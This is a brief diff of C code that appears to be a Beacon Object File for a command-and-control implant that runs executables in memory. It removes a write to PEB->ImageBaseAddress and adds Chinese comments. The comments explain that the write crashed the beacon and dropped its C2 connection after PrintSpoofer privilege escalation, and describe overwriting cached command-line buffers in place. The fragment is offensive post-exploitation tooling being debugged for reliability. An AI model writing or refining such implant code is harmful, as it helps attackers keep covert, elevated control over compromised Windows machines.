@@ -259,7 +259,9 @@ void go(char* args, int len)
             cl->Length = (USHORT)(wlen - 2);
             cl->MaximumLength = (USHORT)wlen;
         }
-        *(BYTE**)(peb + (sizeof(void*) == 8 ? 0x10 : 0x08)) = base;   // PEB->ImageBaseAddress
+        /* 绝不要改 PEB->ImageBaseAddress！PrintSpoofer 成功后信标继续跑，它自己的 GetModuleHandle(NULL) /
+           GetModuleFileName 要拿回自己的映像基址；被我们改成映射后的 EXE 基址 → beacon 后续崩溃/断连。
+           实测：窗口弹出来了（CreateProcessAsUser 成功），但 C2 随即断线，就是这条。 */
         /* 实测：GetCommandLineW 返回进程启动时缓存的缓冲，改 PEB 的指针/长度无效。
            所以把它指向的那块内存**原地覆盖**成我们的命令行（放得下才覆盖，否则截断）。 */
         /* 同样处理 ANSI 版缓存（msvcrt 的 __getmainargs 走它） */
